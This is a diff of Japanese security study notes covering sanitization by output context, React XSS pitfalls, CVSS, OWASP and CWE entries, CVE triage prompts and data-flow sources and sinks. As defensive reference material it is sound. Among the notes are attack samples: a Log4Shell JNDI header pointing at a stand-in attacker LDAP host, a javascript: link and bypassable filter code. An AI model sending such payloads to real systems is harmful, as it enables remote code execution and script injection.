+        RBAC:  #// Role-based access control。ロール ベース アクセス 制御  #ref: ${typrm_files}/ref/Network/ACL_RBAC.html
             ロール: #keyword: RBAC role
+        ファイアーウォール:  #search: iptables
         チャンネル:  #// どの媒体・経路を通じて届けるか  #search: PublicError
         リモート: #keyword: リモート接続 権限
             直接 SSH ログインができるなら、権限の弱いユーザーで直接サービスがあるサーバーへログインしたほうがセキュリティ的に良いでしょう。
             ポートを公開しないことで守るべき入口を一つに絞ることができます。
+        #↓ ...
         テスト:  #search: 権限 テスト
-        ファイアーウォール:  #search: iptables
+        エスカレーション:  #// 権限のエスカレーション
+            割り当てられた権限より広い範囲のアクセス権を不正に獲得してしまう脆弱性
     Secret Zero 問題:  #keyword: Secret Zero Problem,  シークレット・ゼロ問題,  Secret Zero,  Secret 0,  secret0,  last one key of key 鍵の鍵 最後に残る鍵 最初の鍵 ゼロ ブートストラップ問題に似た問題
         #ref: https://infisical.com/blog/solving-secret-zero-problem
         #ref: https://www.google.com/search?q=Secret+Zero+Problem
@@ -2231,6 +2303,16 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                 #search: scp, https, sftp
             鍵の管理:
                 #search: delayed scp
+        署名: #keyword:  #// データ作成者の証明
+            証明内容: #keyword: 署名 証明内容   #// 受信者が署名者の署名を確認する場合
+                通信相手の公開鍵を登録したとき（承認時）に受け取り、
+                相手を識別できる名前（クライアント識別子。一般に公開情報）と紐付けて保存しておいた公開鍵を使って、
+                受信したデータが、その公開鍵に対応する秘密鍵を持つ相手によって署名され、
+                署名後に改変されていないことを検証します。
+                JWT なら、ペイロードに書かれた名前なども署名の対象に含まれるため、
+                登録したときの通信相手がそう名乗ったことと、その主張が改変されていないことが分かります。
+            公開鍵（署名）: 受信者にとっては、クライアント登録時の通信相手（クライアント）を表します。
+            秘密鍵（署名）: 送信者にとっては、公開鍵を渡した相手（サーバー）の１つであることを表します。外には出ません
         パスワード:  #search: password
     防御, 対処: #// ネットワークを使った悪意のある操作をさせない方法
         IPA:  #// 安全なウェブサイトの作り方,  安全な SQL の呼び出し方
@@ -2295,6 +2377,8 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
             - static link すると更新できなくなる（Go言語のデメリット）
             - セキュアな コンパイル オプション（ソース パッケージ の場合
         #search: ID, 個人情報, パスワード, 暗号, 乱数
+        パラメーター改ざんへの対策:
+        認証情報の漏洩・悪用への対策:
         バックポート: #keyword: backport
             セキュリティパッチなどを、古いバージョンに適用すること
         実行ファイルの数: #keyword: executable file count for security
@@ -2544,7 +2628,7 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                 | クライアント側で制御します | サーバー側で制御します |
         X-XSS-Protection: #keyword:  #ref: https://developer.mozilla.org/ja/docs/Web/HTTP/Headers/X-XSS-Protection
             使わないでください
-        バリデーション: #keyword: validation,  入力値のチェック  #// varidation ではない
+        バリデーション: #keyword: validation,  入力値のチェック  #// varidation, ベリフィケーション ではない
             効果:
                 概要: DoS 攻撃, オーバーフロー, リソース枯渇
                 参考:
@@ -2612,23 +2696,67 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                 #search: SQL インジェクション
                 #search: OS command injection
                 #search: サニタイジング
-        サニタイジング, サニタイズ: #keyword:サニタイジング, サニタイズ   #// スクリプトの無効化
-            #// 通常、出力時に行います。
+        サニタイジング, サニタイズ: #keyword: サニタイジング, サニタイズ   #// スクリプトの無効化
+            実施場所: 通常、出力時に行います。 DB には生の値を入れます
             エスケープとの違い:
                 エスケープ: 小なり記号等を文字実体参照に変換すること
                 サニタイズ: HTML から JavaScript 実行の可能性のある要素や属性を取り除くこと
+            具体策: |
+                | 出力先        | 特別な意味を持つもの     | 対処                               |
+                |---------------|--------------------------|------------------------------------|
+                | HTML          | `<` `>` `&` `"` `'`      | HTML エスケープ                    |
+                | HTML 属性値   | `"` `'` 空白             | 引用符で囲んでからエスケープ       |
+                | JavaScript 内 | `'` `"` `</script>` 改行 | JSON エンコード                    |
+                | URL のクエリ  | `?` `&` `=` `#` `%`      | パーセントエンコード               |
+                | SQL           | `'` `--`                 | プレースホルダ（バインド変数）     |
+                | OS コマンド   | `;` `&` `\|` `` ` `` `$` | シェルを介さない引数配列渡し       |
+                | ファイルパス  | `../` `/` NUL            | 正規化後に基準ディレクトリ内か検査 |
             React 等:
-                自動的に行われます
-            JavaScript: |  #ref: https://cybersecurity-jp.com/security-measures/33684
-                output = htmlentities( message );
+                自動的に行われます:
+                    <div>{userInput}</div>            // 安全
+                    <input value={userInput} />       // 安全
+                抜け穴:
+                    （資料）:  #ref: ${typrm_files}/ref/Network/React_sanitize_exceptions.html
+                        #search: 型チェックの健全性と完全性  #ref: ${typrm_files}/ref/JavaScript/soundness_completeness.html
+                    dangerouslySetInnerHTML: |
+                        <div dangerouslySetInnerHTML={{ __html: userInput }} />  // 危険
+                    href:
+                        対象: |
+                            <a href={url}>          // javascript: が通り得る
+                            <iframe src={url} />
+                            <img src={url} />
+                            <form action={url}>
+                            <button formAction={url} />
+                            <link href={url} />
+                            <use href={url} />        // SVG
+                        url: URL の中身（url 変数の値）をユーザーが決められる場合のみ対象
+                        new URL() を使う:
+                    innerHTML: |
+                        ref.current.innerHTML = userInput                        // React を迂回している
+                    スプレッド:
+                        <div {...propsFromApi} />  // propsFromApi に dangerouslySetInnerHTML が含まれ得る
+                        外部由来のオブジェクトをそのままスプレッドしないでください。使うキーを明示的に取り出します。
+                    <script>:
+                        サーバーが生成する <script>～</script> の中に、動的な値を印字しない。
+                        状態は type="application/json" か data-* 属性で渡し、そこでは < を必ずエスケープする。
+                    react-markdown:  #// npm
+                        以下のようなコードは危険です: |
+                            [クリック](javascript:alert(1))
+                    SSR での状態埋め込み:
+                多層防御:  #// サニタイズが失敗したときに被害を止めるための仕組み
+                    CSP の style-src 'unsafe-inline'  #search: unsafe-inline CSP
+                フレッシュトークン: HttpOnly + Secure + SameSite の Cookie に置き
+                アクセストークン: メモリ（state や module スコープ変数）に置く構成が安全です。
+            JavaScript: | #// 手動の場合（非推奨） #ref: https://cybersecurity-jp.com/security-measures/33684
+                    output = htmlentities( message );
 
-                function  htmlentities(str) {
-                    return String(str)
-                        .replace(/&/g, "&amp;")
-                        .replace(/"/g, "&quot;")
-                        .replace(/</g, "&lt;")
-                        .replace(/>/g, "&gt;");
-                }
+                    function  htmlentities(str) {
+                        return String(str)
+                            .replace(/&/g, "&amp;")
+                            .replace(/"/g, "&quot;")
+                            .replace(/</g, "&lt;")
+                            .replace(/>/g, "&gt;");
+                    }
             PHP: htmlspecialchars
         ゼロ トラスト: #keyword:
             Zero Trust Architecture, NIST SP800-207: #keyword:
@@ -2665,12 +2793,215 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
             参考:
                 常時SSLでもCookieのSecure属性が必要な理由:
                     #ref: https://www.youtube.com/watch?v=yXNOJE9kGK8
+    弱点（脆弱性）: #keyword: security weakness
+    脆弱性, 弱点: #keyword:  #// vulnerability ヴァルネラビリティ
+        CVE: #keyword:  #ref: https://www.cve.org/  #// 世界共通の脆弱性の番号
+            関連:
+                CVE.report: #ref: https://cve.report/software/minio/minio
+        CVSS: #keyword:  #// Common Vulnerability Scoring System  #ref: ${typrm_files}/ref/Network/CVSS_vector_guide.html
+            スコア:
+                None (0.0)
+                Low (0.1-3.9)
+                Medium (4.0-6.9)
+                High (7.0-8.9)
+                Critical (9.0-10.0)
+            スコア階層:
+                Base Score: 脆弱性そのものの技術的な特性
+                Temporal Score: 現状スコア。Base に加えて「攻撃コードの有無」「対策状況」などの時間変化する要素を加味した値。
+                Environmental Score: 環境スコア。さらに自組織の環境(資産の重要度など)を加味した値。
+            CVSS ベクター: #keyword: CVSS vector  #// CVSS(Common Vulnerability Scoring System)で算出したスコアの根拠となる評価項目を、1行の文字列として並べたもの
+                サンプル: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:L/A:N
+                ビューアー:  #ref: ${typrm_files}/ref/Network/CVSS_vector_guide.html
+                    - CVSS ベクター 文字列を貼り付けると、内容が分かりやすく表示されます。
+                    - 攻撃元の位置は、環境スコアを考慮した場合、大きく異なります。 #search: 仲介透過性分類
+                環境スコア ビューアー:  #ref: ${typrm_files}/ref/Network/CVSS_environmental_score_guide.html
+                サイト:  #ref: https://www.first.org/cvss/calculator/3.1#CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:H
+                    #// 上記ビューアーのほうが見やすい
+        OWASP Top 10: #keyword:
+            #ref: https://top10.owasp.org/2025/
+            #ref: https://top10.owasp.org/2025/ja/
+            （ID の書き方）:
+                コード中のフル表記: OWASP-Top10-2025-A01
+                文書中のフル表記: OWASP Top 10 2025 A01 (Broken Access Control)
+                同じ文書中の略記: A01:2025 または A01
+            #↓ 数字は順位です
+            A01:2025, アクセス制御の不備: #keyword: OWASP-Top10-2025-A01, Broken Access Control  #ref: https://owasp.org/Top10/2025/A01_2025-Broken_Access_Control/
+            A07:2025, 認証の不備:  #keyword: OWASP-Top10-2025-A07, Authentication Failures  #ref: https://top10.owasp.org/2025/ja/A07_2025-Authentication_Failures/
+                認証を使っていない場合:
+                    脆弱性には該当しませんが、
+                    CWE-306(重要な機能に対する認証の欠如)
+                    CWE-291(認証を IP アドレスに依存すること)
+                    そのサブネット内の端末が 1 台でも侵害されると、そこがそのまま足場になります。
+        CWE:  #glossary:
+            概要:
+                検索（MITRE）: #keyword: MITRE CWE  #ref: https://cwe.mitre.org/index.html  >> CWE-____（と入力：右上）
+                IPA による説明:  #ref: https://www.ipa.go.jp/security/vuln/scap/cwe.html
+                不完全な一覧（政府）:  #ref: https://nvd.nist.gov/vuln/weaknesses#:~:text=Related%20Activities  #// 一覧表示まで少し時間がかかります
+            CWE-79 Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting'):
+            CWE-178 大文字の機密扱いの不適切な取り扱い:
+                エスケープにマッチしない: |  #focus: script  #// Script が安全な内容に置き換えられませｎ
+                    public String preventXSS(String input, String mask) {
+                        return input.replaceAll("script", mask);
+                    }
+            CWE-252 Unchecked Return Value / 戻り値の未検証):
+            CWE-284 不適切なアクセス制御:
+                認証・認可 などいずれかの不具合により、与えられるべきではない権限が使われます
+                非常に抽象度が高い分類なので、分類項目としても不適切です
+            CWE-287 Improper Authentication 不適切な認証:
+                CWE-295 Improper Certificate Validation 不適切な証明書検証:
+                    #search: OWASP-Top10-2025-A07
+            CWE-400系 不適切なリソース管理:
+                CWE-770 Allocation of Resources Without Limits or Throttling 制限のないリソース割り当て:
+                CWE-409 Improper Handling of Highly Compressed Data / Data Amplification:
+            CWE-942（Permissive Cross-domain Security Policy with Untrusted Domains):
+        脆弱性調査: #keyword:
+            脆弱性調査プロンプト: #keyword:
+                （軽いモデルを使う設定にしてから）
+                次の脆弱性と対象機能名を説明してください。 CVSS スコアと CVSSベクターも示してください。
+                対象機能を使っているかいないかを判定するために、検索キーワード（パッケージ名やクラス名やメソッド名や設定名など）を挙げてください。
+                CVE-____
+            言語別バージョン確認方法: #keyword: 脆弱性調査
+                Python:
+                    poetry.lock ファイルを全文検索:
+                        パッケージ名のサンプル:
+                            - cryptography
+                            - Django
+                Go 言語:
+                    対象の Repository 名 を調べます:
+                        Repository 名 のサンプル:  #// import に指定する名前
+                            - go.uber.org/zap
+                            - codeberg.org/mellium/sasl  #ref: https://pkg.go.dev/mellium.im/sasl
+                    全文検索します:  #// 全文検索すると ____.go や go.sum も検索対象になります
+                        詳細:
+                            Go 言語 の import から（全文検索）:
+                                Repository 名 の検索:  #ref: https://pkg.go.dev/
+                            go.sum から検索:
+                                調査対象のファイルを一覧します:
+                                    find . | grep "\(go.mod\|go.sum\)"
+                                go.sum の中を Repository 名 で検索します:
+                    Go 言語のバージョンを調べます:
+                        #search: Go version in executable binary file
+                サービス, パッケージ:
+                    バージョン番号: rpm -qa
+                    サービスの稼働状態:  #// プリインストールされていても Active になっていなければ使っていません
+                        systemctl status
+                            または
+                        ps aux | grep __PartOfPackageOrOthers__
+                    ポートが開いているか:  #// 通常、サービスを Active にすると同時に開く
+                        ss -anp | grep :__PortNum__
+        環境スコア判定プロンプト:  #keyword: CVE分類・環境スコア判定プロンプト, 制御面依存 データ面依存, 仲介透過性分類  #search: CVSS ベクター
+            プロンプト: |  #// 以下を AI の質問に貼り付け、末尾の __CveNumber__ を置き換えてから、送信してください
+                以下の脆弱性情報をもとに、この脆弱性の原因が「制御面依存」か「データ面依存」かどちらの性質かを分類してください。
+                また、唯一インターネットに公開しているアプリケーションサーバーが、
+                その脆弱性を持つサービスのクライアントである場合、CVSS環境スコアが下がるか判定してください。
+
+                - 制御面依存: 脆弱性が、プロトコルの手続きや構造(ルーティング、認証、署名、リクエストの組み立て方など)に起因するもの。
+                    アプリケーション サーバー のみ公開していたら、対象の脆弱性は発生しないもの
+                - データ面依存: 脆弱性が、やり取りされるデータそのもの(内容、量、構造、形式など)に起因するもの。
+                    たとえば、特定の内容が未検証のまま解釈される場合だけでなく、データサイズが膨大である、構造が過度に入れ子になっている、
+                    特定のパターンが繰り返されるなど、データの性質そのものによって引き起こされる脆弱性もここに含む。
+                    アプリケーション サーバー のみ公開していても、ユーザーが入力するデータ（自由入力できるテキストなど）によって脆弱性が発生するもの
+                - 判定不能: 脆弱性の説明だけでは、どちらに起因するか判断できないもの。
+
+                # 出力形式
+                - 分類: (制御面依存 / データ面依存 / 判定不能)
+                - CVSS環境スコア: (下がる / 下がらない)
+                - 根拠: 脆弱性の原因が、なぜその分類になるかを説明する
+                - 確信度: (高 / 中 / 低)
+                - 追加で確認すべき情報: 判定不能、または確信度が低い場合に、何を確認すればよいかを挙げる
+
+                # 入力
+                - CVE番号: __CveNumber__
+        検査対象:  #// OS, ミドルウェア など
+            OS, フレームワーク, ミドルウェア, 外部から提供されたアプリケーション
+        脆弱性チェックを実施しているバージョンの確認:
+        ソーシャル エンジニアリング:
+        回避策, ワークアラウンド:  #// 応急処置
+            非公開の安全性:  #keyword: not published Web API safety
+                #ref: ${typrm_files}/ref/Network-AI.yaml#label: not published Web API safety
+                内部の脅威:
+                ネットワークのセキュリティ:
+                アクセス管理:
+                アプリケーションの脆弱性:
+        個別の脆弱性:
+            XZ Utils CVE-2024-3094:
+                対象バージョン: 5.6.0, 5.6.1
+                発見時の推奨: 5.4.6 などへダウングレード
+                バージョン確認方法:  #ref: https://piyolog.hatenadiary.jp/entry/2024/04/01/035321
+                    (bash): for xz_p in $(type -a xz | awk '{print $NF}' | uniq); do strings "$xz_p" | grep "xz (XZ Utils)" || echo "No match found for $xz_p"; done
+                        z (XZ Utils) 5.2.2
+            Spring4Shell: #keyword:  #// 2022年 Java の Spring Framework の脆弱性を突いた攻撃
+                関連: #search: CVE-2022-22963
+                公式:
+                    脆弱性: #ref: https://www.lunasec.io/docs/blog/spring-rce-vulnerabilities/
+                    VMware: #ref: https://tanzu.vmware.com/security/cve-2022-22963
+                対象:
+                    JDK, Spring Core:
+                        9以降
+                        import org.springframework.core.Ordered;
+            CVE-2022-22963: #keyword:
+                Spring Cloud Function:
+                    3.1.6, 3.2.2, およびそれ以前
+                    3.1.7, 3.2.3 は対策済み
+                攻撃内容:
+                    ルーティング機能を使用する場合、ユーザーは特別に細工された SpEL をルーティング式として提供して、
+                    ローカルリソースにアクセスする可能性があります。
+            Log4Shell: #keyword:  #// 2021年 log4j の脆弱性を突いた攻撃
+                攻撃方法:
+                    攻撃者のPC:
+                        攻撃者は、ログに記録される可能性のあるヘッダーフィールドにJNDIルックアップを挿入します:
+                            ヘッダー:
+                                User-Agent: ${jndi:ldap://eil.xa/x}
+                            防御: WAF
+                    脆弱なサーバー:
+                        悪意のある文字列はログ記録のためにlog4jに渡されます:
+                            防御: log4j を無効にします
+                        脆弱性のあるバージョンのlog4jがログを処理します:
+                            防御: log4j を最新版に更新します
+                        log4jは文字列を補間し、悪意のあるLDAPサーバーにクエリを実行します:
+                            防御: JNDI look up を無効にします
+                    悪意のある LDAP サーバー:
+                        LDAPサーバーは、悪意のあるJavaクラスを含むディレクトリ情報で応答します:
+                            防御: （不明）
+                    脆弱なサーバー(2):
+                        JAVAは悪意のあるJavaクラスを逆シリアル化し、実行します:
+                            防御: リモート実行を禁止します
+                参考:
+                    #search: log4j
+                    #ref: https://www.nginx.co.jp/blog/mitigating-the-log4j-vulnerability-cve-2021-44228-with-nginx/
+            RCE脆弱性: #keyword:  #// remote code execution
+            log4j: #keyword:  #// ログ ライブラリ の脆弱性
+                攻撃: #search: Log4Shell
+                    対策済みバージョン: log4j 2.16以降, log4j 1.x はこの脆弱性は無い
+                        ただし、Log4j 1.xはすでに開発およびサポートが終了しているため、後継製品への移行を強く推奨します。
+                状況:
+                    nginx: #search: nginx log4j
+                参考:
+                    JPCERT/CC: #ref: https://jvn.jp/vu/JVNVU96768815/
+                    IPA: #ref: https://www.ipa.go.jp/security/ciadr/vul/alert20211213.html
+            Django: #keyword: Django 脆弱性
+                検索: #ref: https://www.google.com/search?q=django+脆弱性
+                セキュリティ アップデート をしていないバージョン:
+                    バージョン 3 系以下 in 2022-06-21
+                    #ref: https://www.djangoproject.com/download/ >> Unsupported previous releases
+                SQL インジェクション:
+                    3.1.0 .. 3.1.12,  3.2.0 .. 3.2.4  #ref: https://jvndb.jvn.jp/ja/contents/2021/JVNDB-2021-008920.html
+                パストラバーサル:
+                    2.2.0 .. 2.2.17,  3.0.0 .. 3.0.11,  3.1.0 .. 3.1.5  #ref: https://jvndb.jvn.jp/ja/contents/2021/JVNDB-2021-003141.html
+        レッド チーミング: #keyword: Red Teaming
+            概要: 社内の独立した脆弱性検証チーム
+            活動: 不正侵入の試み, 脆弱性評価
+            自動化: BAS(Breach&Attack Simulation)や自動侵害ソリューション（Automated Pentesting tool）など
+            #ref: https://www2.deloitte.com/jp/ja/blog/cyber/2023/the-past-and-future-of-red-teaming.html
+        攻撃: #search: network attack
+        関連 >> SBOM:  #search: SBOM
     攻撃: #keyword: network attack  #// ネットワークを使った悪意のある操作
         ソーシャルエンジニアリング攻撃: #keyword:
         LPE, ローカル権限昇格, root 権限昇格: #keyword:  #// Local Privilege Escalation
             - システムに一般ユーザーとしてログインできているユーザーが root 権限を取得できてしまい、システムの破壊などができてしまいます
             - 外から直接 root を取る攻撃ではありません
         RCE, リモートコード実行:
+        LFI, アプリ経由のファイル読み取り: #keyword:
         ランサムウェア攻撃: #keyword:  #// 復号するために身代金を要求します
             概要: ランサム（Ransom）は、一般的には身代金という意味。システムに侵入し、大事なデータを暗号化し、復号するために身代金を要求します
             ニコニコ, KADOKAWA (2024-08-11 時点の情報):
@@ -2759,10 +3090,10 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                         病院など:
                             厚生労働省へ連絡すると専門家を手配されるようになった
                 上念司チャンネル 動画:  #ref: https://youtu.be/wntLZbnZfYo?si=74qP4mDjtrTpFV0L
-                    #// 元内閣衛星情報センター次長、茂田忠良氏に訊く
-                    別件、ロックビット（犯人）に日本の警察庁のサイバー局、修復ソフト
-                    日本の企業はアメリカと違って保険が無いから（財務省の方針で）意外と対策している
-                    払ったビットコインを取り替えす。シギント機関
+                    元内閣衛星情報センター次長、茂田忠良氏に訊く:
+                        別件、ロックビット（犯人）に日本の警察庁のサイバー局、修復ソフト
+                        日本の企業はアメリカと違って保険が無いから（財務省の方針で）意外と対策している
+                        払ったビットコインを取り替えす。シギント機関
                 カスペルスキー:
                     ニコニコを攻撃したのはロシアのハッカー集団。
                     EU との合意で、Windows は、カーネルレベルへのアクセス権をセキュリティソフトの開発者に
@@ -2837,7 +3168,11 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                     - dangerouslySetInnerHTML はエスケープなし
                 Django:
                     テンプレート: エスケープあり(OK)  #ref: https://orangain.hatenablog.com/entry/20080822/1219310039
+        パラメーター改ざん: #keyword: parameter tampering,  パラメーター ダンパリング
+            （分類）: Broken Access Control  #search: OWASP-Top10-2025-A01
+            範囲: 本人  #// CSRF トークン が持つ権限（ユーザーごとの権限）を越えたときに拒否する必要があります。
         CSRF, XSRF: #keyword: CSRF, XSRF, クロスサイト リクエスト フォージェリ
+            （分類）: Broken Access Control  #search: OWASP-Top10-2025-A01
             保護対象: フロントエンドとバックエンドの接続部分
             攻撃内容:
                 なりすましの防止。
@@ -3076,6 +3411,10 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
             #// 悪意のある人が設置した attacker.example.com サーバーに HTTP リクエストを出すことで文字が伝わってしまいます
             #ref: https://speakerdeck.com/lmt_swallow/css-injection-plus-plus-ji-cun-shou-fa-falsegai-guan-todui-ce?slide=11
             #ref: ${typrm_files}/ref/Network-AI.yaml#label: CSS security risk
+        中間者攻撃: #keyword:  #// 通信を行う2者（ユーザーとサーバーなど）の間に第三者がこっそり割り込み、データの盗聴や改ざんを行う
+            リスク許容判定 >> 社内 LAN:  #keyword: 中間者攻撃 リスク
+                経路に何が含まれるか … 同一ホスト内で完結するか、スイッチを跨ぐか、拠点間や VPN を通るか
+                その DB に何が入っているか … 個人情報や決済情報があれば、法令や業界基準で要求される場合があります
         イベントハンドラーの print 出力:  #// 未確認
             out.println("<a name=\"#\" onclick= \"alert('" + escape(word) + "')\">");
             <a name="#" onclick= "alert('') any code \')">
@@ -3099,6 +3438,8 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
             AI がプラグインから情報を得て漏洩させる
         リポジトリへの攻撃:
             #ref: https://gigazine.net/news/20251125-shai-hulud-1k-npm-packages-27k-github-infected/
+        ハードウェア:
+            悪意あるUSBケーブル:  #ref: ${typrm_files}/ref/Network-AI.yaml#malicious USB cable
     クラウド:
         ZIPアーカイブのスキャンを開始  #ref: https://softantenna.com/blog/microsoft-scan-password-protected-zip-files/
     漏洩, 合鍵:  #// センシティブな情報、重要情報 が対象
@@ -3133,133 +3474,64 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                     - アクセス権の設定の失敗
                 脆弱性ハッキング:
                     システムへのアクセス
-    脆弱性: #keyword:  #// vulnerability ヴァルネラビリティ
-        CVE: #keyword:  #ref: https://www.cve.org/  #// 世界共通の脆弱性の番号
-            関連:
-                CVE.report: #ref: https://cve.report/software/minio/minio
-        CVSS: #keyword:  #// Common Vulnerability Scoring System
-            None (0.0)
-            Low (0.1-3.9)
-            Medium (4.0-6.9)
-            High (7.0-8.9)
-            Critical (9.0-10.0)
-        CWE:  #glossary:
-            CWE-178 大文字の機密扱いの不適切な取り扱い:
-                エスケープにマッチしない: |  #focus: script  #// Script が安全な内容に置き換えられませｎ
-                    public String preventXSS(String input, String mask) {
-                        return input.replaceAll("script", mask);
-                    }
-        検査対象:  #// OS, ミドルウェア など
-            OS, フレームワーク, ミドルウェア, 外部から提供されたアプリケーション
-        ソーシャル エンジニアリング:
-        回避策, ワークアラウンド:  #// 応急処置
-            非公開の安全性:  #keyword: not published Web API safety
-                #ref: ${typrm_files}/ref/Network-AI.yaml#label: not published Web API safety
-                内部の脅威:
-                ネットワークのセキュリティ:
-                アクセス管理:
-                アプリケーションの脆弱性:
-        言語別バージョン確認方法: #keyword: 脆弱性調査
-            Python:
-                poetry.lock ファイルを全文検索:
-                    パッケージ名のサンプル:
-                        - cryptography
-                        - Django
-            Go 言語:
-                対象の Repository 名 を調べます:
-                    Repository 名 のサンプル:  #// import に指定する名前
-                        - go.uber.org/zap
-                        - codeberg.org/mellium/sasl  #ref: https://pkg.go.dev/mellium.im/sasl
-                全文検索します:  #// 全文検索すると ____.go や go.sum も検索対象になります
-                    詳細:
-                        Go 言語 の import から（全文検索）:
-                            Repository 名 の検索:  #ref: https://pkg.go.dev/
-                        go.sum から検索:
-                            調査対象のファイルを一覧します:
-                                find . | grep "\(go.mod\|go.sum\)"
-                            go.sum の中を Repository 名 で検索します:
-                Go 言語のバージョンを調べます:
-                    #search: Go version in executable binary file
-            サービス, パッケージ:
-                バージョン番号: rpm -qa
-                サービスの稼働状態:  #// プリインストールされていても Active になっていなければ使っていません
-                    systemctl status
-                        または
-                    ps aux | grep __PartOfPackageOrOthers__
-                ポートが開いているか:  #// 通常、サービスを Active にすると同時に開く
-                    ss -anp | grep :__PortNum__
-        個別の脆弱性:
-            XZ Utils CVE-2024-3094:
-                対象バージョン: 5.6.0, 5.6.1
-                発見時の推奨: 5.4.6 などへダウングレード
-                バージョン確認方法:  #ref: https://piyolog.hatenadiary.jp/entry/2024/04/01/035321
-                    (bash): for xz_p in $(type -a xz | awk '{print $NF}' | uniq); do strings "$xz_p" | grep "xz (XZ Utils)" || echo "No match found for $xz_p"; done
-                        z (XZ Utils) 5.2.2
-            Spring4Shell: #keyword:  #// 2022年 Java の Spring Framework の脆弱性を突いた攻撃
-                関連: #search: CVE-2022-22963
-                公式:
-                    脆弱性: #ref: https://www.lunasec.io/docs/blog/spring-rce-vulnerabilities/
-                    VMware: #ref: https://tanzu.vmware.com/security/cve-2022-22963
-                対象:
-                    JDK, Spring Core:
-                        9以降
-                        import org.springframework.core.Ordered;
-            CVE-2022-22963: #keyword:
-                Spring Cloud Function:
-                    3.1.6, 3.2.2, およびそれ以前
-                    3.1.7, 3.2.3 は対策済み
-                攻撃内容:
-                    ルーティング機能を使用する場合、ユーザーは特別に細工された SpEL をルーティング式として提供して、
-                    ローカルリソースにアクセスする可能性があります。
-            Log4Shell: #keyword:  #// 2021年 log4j の脆弱性を突いた攻撃
-                攻撃方法:
-                    攻撃者のPC:
-                        攻撃者は、ログに記録される可能性のあるヘッダーフィールドにJNDIルックアップを挿入します:
-                            ヘッダー:
-                                User-Agent: ${jndi:ldap://eil.xa/x}
-                            防御: WAF
-                    脆弱なサーバー:
-                        悪意のある文字列はログ記録のためにlog4jに渡されます:
-                            防御: log4j を無効にします
-                        脆弱性のあるバージョンのlog4jがログを処理します:
-                            防御: log4j を最新版に更新します
-                        log4jは文字列を補間し、悪意のあるLDAPサーバーにクエリを実行します:
-                            防御: JNDI look up を無効にします
-                    悪意のある LDAP サーバー:
-                        LDAPサーバーは、悪意のあるJavaクラスを含むディレクトリ情報で応答します:
-                            防御: （不明）
-                    脆弱なサーバー(2):
-                        JAVAは悪意のあるJavaクラスを逆シリアル化し、実行します:
-                            防御: リモート実行を禁止します
-                参考:
-                    #search: log4j
-                    #ref: https://www.nginx.co.jp/blog/mitigating-the-log4j-vulnerability-cve-2021-44228-with-nginx/
-            RCE脆弱性: #keyword:  #// remote code execution
-            log4j: #keyword:  #// ログ ライブラリ の脆弱性
-                攻撃: #search: Log4Shell
-                    対策済みバージョン: log4j 2.16以降, log4j 1.x はこの脆弱性は無い
-                        ただし、Log4j 1.xはすでに開発およびサポートが終了しているため、後継製品への移行を強く推奨します。
-                状況:
-                    nginx: #search: nginx log4j
-                参考:
-                    JPCERT/CC: #ref: https://jvn.jp/vu/JVNVU96768815/
-                    IPA: #ref: https://www.ipa.go.jp/security/ciadr/vul/alert20211213.html
-            Django: #keyword: Django 脆弱性
-                検索: #ref: https://www.google.com/search?q=django+脆弱性
-                セキュリティ アップデート をしていないバージョン:
-                    バージョン 3 系以下 in 2022-06-21
-                    #ref: https://www.djangoproject.com/download/ >> Unsupported previous releases
-                SQL インジェクション:
-                    3.1.0 .. 3.1.12,  3.2.0 .. 3.2.4  #ref: https://jvndb.jvn.jp/ja/contents/2021/JVNDB-2021-008920.html
-                パストラバーサル:
-                    2.2.0 .. 2.2.17,  3.0.0 .. 3.0.11,  3.1.0 .. 3.1.5  #ref: https://jvndb.jvn.jp/ja/contents/2021/JVNDB-2021-003141.html
-        レッド チーミング: #keyword: Red Teaming
-            概要: 社内の独立した脆弱性検証チーム
-            活動: 不正侵入の試み, 脆弱性評価
-            自動化: BAS(Breach&Attack Simulation)や自動侵害ソリューション（Automated Pentesting tool）など
-            #ref: https://www2.deloitte.com/jp/ja/blog/cyber/2023/the-past-and-future-of-red-teaming.html
-        攻撃: #search: network attack
-        関連 >> SBOM:  #search: SBOM
+    データフロー解析:
+        ソースとシンク: #keyword: source sink,  ソース シンク  #// シンクは排水口
+            ソース:  #// 攻撃者が制御できる値が入ってくる場所
+                ブラウザー: location.href / .hash / .search / .pathname
+                    document.referrer / document.URL / document.cookie
+                    window.name
+                    postMessage の event.data
+                    localStorage / sessionStorage
+                    fetch / XHR のレスポンス
+                サーバー:
+                    HTTP のクエリ、ボディ、パスパラメータ、ヘッダー、Cookie
+                    アップロードされたファイルの中身とファイル名
+                    環境変数、コマンドライン引数
+                    DB から読み出した値（過去に汚染された値が保存されている場合）
+                    外部 API のレスポンス
+            シンク: |  #// その値が渡ると危険な処理を引き起こす場所
+                |脆弱性                  |シンクの例                                                                                          |
+                |---------------------|-----------------------------------------------------------------------------------------------|
+                |DOM XSS              |`innerHTML`、`document.write`、`eval`、`setTimeout(文字列)`、`new Function`、`setAttribute('on*', ...)`|
+                |SQLi                 |クエリ文字列を組み立てて渡す `execute` / `query`                                                             |
+                |コマンドインジェクション         |`system`、`exec`、`Runtime.exec`、`subprocess` の `shell=True`                                     |
+                |パストラバーサル             |`open`、`readFile`、`sendFile` のパス引数                                                             |
+                |SSRF                 |`fetch`、`requests.get`、`curl` の URL 引数                                                         |
+                |オープンリダイレクト           |`location.href` への代入、`Location` ヘッダー                                                           |
+                |デシリアライズ              |`pickle.loads`、`ObjectInputStream.readObject`、`yaml.load`                                      |
+                |LDAP / XPath インジェクション|各クエリの実行関数                                                                                      |
+            汚染フロー: taint flow 無害化されずに値が流れる経路
+            関係図: |
+                ソース ──→ (伝播) ──→ サニタイザ ──→ シンク
+                攻撃者が制御可能    変換・代入   ここで断ち切る   危険な処理
